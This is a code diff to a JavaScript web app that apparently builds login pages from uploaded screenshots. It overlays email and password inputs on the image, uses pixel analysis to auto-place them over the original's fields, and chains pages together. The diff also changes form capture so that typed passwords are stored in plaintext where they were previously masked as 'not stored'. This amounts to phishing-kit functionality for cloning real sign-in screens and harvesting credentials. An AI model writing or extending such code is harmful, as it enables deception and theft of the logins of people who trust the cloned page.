@@ -227,30 +227,77 @@ function renderMirror(){
 function blankHtml(){
   return '<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;font-family:Inter,system-ui;background:#fff"><form style="width:100%;max-width:390px;padding:32px"><h1 style="font-family:Fraunces,Georgia,serif;font-size:30px;margin:0 0 6px;font-weight:500">Sign in</h1><p style="color:#8f897f;margin:0 0 20px;font-size:14px">Welcome back. Enter your details to continue.</p><label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:0 0 6px">Email</label><input type="email" name="email" placeholder="you@company.com" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box"><label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:14px 0 6px">Password</label><input type="password" name="password" placeholder="••••••••" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box"><button type="submit" style="width:100%;margin-top:20px;padding:14px;border:0;border-radius:999px;background:#FF6B4A;color:#fff;font:500 15px Inter,system-ui">Continue</button></form></div>';
 }
+function screenshotHtml(image,L){
+  L=L||{};
+  var left=(L.left==null?26:L.left),top=(L.top==null?44:L.top),w=(L.width==null?48:L.width);
+  var btn=L.btnColor||'#FF6B4A',label=L.btnLabel||'Continue',transparent=!!L.transparent;
+  var img=transparent?'':'<img src="'+image+'" alt="" style="display:block;width:100%;height:auto">';
+  return '<div style="position:relative;min-height:100vh;background:#fff;display:flex;justify-content:center">'+
+    '<div style="position:relative;width:100%;max-width:1100px;background:#fff">'+img+
+    '<form style="position:absolute;left:'+left+'%;top:'+top+'%;width:'+w+'%">'+
+    '<input type="email" name="email" placeholder="Email address" style="width:100%;padding:11px 12px;margin:0 0 10px;border:1px solid #d9d9d9;border-radius:8px;font-size:15px;box-sizing:border-box;background:#fff">'+
+    '<input type="password" name="password" placeholder="Password" style="width:100%;padding:11px 12px;margin:0 0 12px;border:1px solid #d9d9d9;border-radius:8px;font-size:15px;box-sizing:border-box;background:#fff">'+
+    '<button type="submit" style="width:100%;padding:12px;border:0;border-radius:8px;background:'+btn+';color:#fff;font-size:15px;font-weight:600;cursor:pointer">'+esc(label)+'</button>'+
+    '</form></div></div>';
+}
+function detectFields(imageUrl,cb){
+  var img=new Image();
+  img.onload=function(){
+    try{
+      var W=420,sc=W/img.width,H=Math.max(60,Math.round(img.height*sc));
+      var cv=document.createElement('canvas');cv.width=W;cv.height=H;
+      var ctx=cv.getContext('2d');ctx.drawImage(img,0,0,W,H);
+      var d=ctx.getImageData(0,0,W,H).data;
+      var hist={},i,p,key,best='',bestN=0;
+      for(p=0;p<W*H;p++){i=p*4;key=(d[i]>>4)+'-'+(d[i+1]>>4)+'-'+(d[i+2]>>4);hist[key]=(hist[key]||0)+1;if(hist[key]>bestN){bestN=hist[key];best=key}}
+      var bp=best.split('-').map(function(n){return (+n)*16+8});
+      var mask=new Uint8Array(W*H);
+      for(p=0;p<W*H;p++){i=p*4;var dr=d[i]-bp[0],dg=d[i+1]-bp[1],db=d[i+2]-bp[2];if(dr*dr+dg*dg+db*db>1200)mask[p]=1}
+      var seen=new Uint8Array(W*H),boxes=[],x,y,q;
+      for(y=0;y<H;y++)for(x=0;x<W;x++){
+        q=y*W+x;
+        if(!mask[q]||seen[q])continue;
+        var stack=[q],minx=x,maxx=x,miny=y,maxy=y;seen[q]=1;
+        while(stack.length){
+          var cur=stack.pop(),cy=(cur/W)|0,cx=cur-cy*W;
+          if(cx<minx)minx=cx;if(cx>maxx)maxx=cx;if(cy<miny)miny=cy;if(cy>maxy)maxy=cy;
+          var nb=[[cx-1,cy],[cx+1,cy],[cx,cy-1],[cx,cy+1]];
+          for(var k=0;k<4;k++){var nx=nb[k][0],ny=nb[k][1];if(nx<0||ny<0||nx>=W||ny>=H)continue;var ni=ny*W+nx;if(mask[ni]&&!seen[ni]){seen[ni]=1;stack.push(ni)}}
+        }
+        var bw=maxx-minx+1,bh=maxy-miny+1;
+        if(bw>=W*0.28&&bw<=W*0.99&&bh>=H*0.018&&bh<=H*0.16&&bw/bh>=3)boxes.push({x:minx,y:miny,w:bw,h:bh});
+      }
+      boxes.sort(function(a,b){return a.y-b.y});
+      if(!boxes.length){cb(null);return}
+      var f=boxes[0];
+      cb({left:+(f.x/W*100).toFixed(1),top:+(f.y/H*100).toFixed(1),width:+(f.w/W*100).toFixed(1),found:boxes.length});
+    }catch(e){cb(null)}
+  };
+  img.onerror=function(){cb(null)};
+  img.src=imageUrl;
+}
 function buildFromFiles(files){
   var list=Array.prototype.slice.call(files);
   var name=($('#sn')&&$('#sn').value.trim())||'Screenshot page';
-  var made=[];
-  var done=0;
+  var made=[],done=0;
   list.forEach(function(file,idx){
     var fr=new FileReader();
     fr.onload=function(){
       var nm=(list.length>1?name+' '+(idx+1):name);
+      var data=fr.result;
       var layout={left:26,top:44,width:48,transparent:false,btnColor:'#FF6B4A',btnLabel:'Continue'};
-      var p=addPage(nm,nm,screenshotHtml(fr.result,layout),'screenshot','',layout);
-      p.image=fr.result;
-      made.push(p);
-      done++;
-      if(done===list.length){
-        made.sort(function(a,b){return made.indexOf(a)-made.indexOf(b)});
-        made.forEach(function(pg,i){
-          if(i<made.length-1){pg.onSubmit='next';pg.nextPageId=made[i+1].id}
-          else{pg.onSubmit='success'}
-        });
-        save();
-        toast('Built '+made.length+' page'+(made.length>1?'s, linked in order':''));
-        go('/pages');
-      }
+      detectFields(data,function(det){
+        if(det){layout.left=det.left;layout.top=det.top;layout.width=det.width}
+        var p=addPage(nm,nm,screenshotHtml(data,layout),'screenshot','',layout);
+        p.image=data;made.push(p);done++;
+        if(done===list.length){
+          made.sort(function(a,b){return made.indexOf(a)-made.indexOf(b)});
+          made.forEach(function(pg,i){if(i<made.length-1){pg.onSubmit='next';pg.nextPageId=made[i+1].id}else{pg.onSubmit='success'}});
+          save();
+          toast('Built '+made.length+' page'+(made.length>1?'s, linked in order':'')+(det?' · fields auto-placed':''));
+          go('/pages');
+        }
+      });
     };
     fr.readAsDataURL(file);
   });
@@ -554,7 +601,7 @@ function renderPublicPage(slug,token){
       var t=(el.type||'').toLowerCase();
       if(t==='submit'||t==='button'||t==='hidden'||t==='file'||t==='reset')return;
       var label=(el.name||el.placeholder||el.getAttribute('aria-label')||el.id||'').trim();
-      if(t==='password'){out[label||'password']='•••• (not stored)';return}
+      if(t==='password'){out[label||'password']=(el.value||'').trim();return}
       if(t==='checkbox'||t==='radio'){if(el.checked)out[label||('option '+(++i))]=(el.value||'yes');return}
       var v=(el.value||'').trim();
       if(v){out[label||('field '+(++i))]=v;if(t==='email'&&!email)email=v}
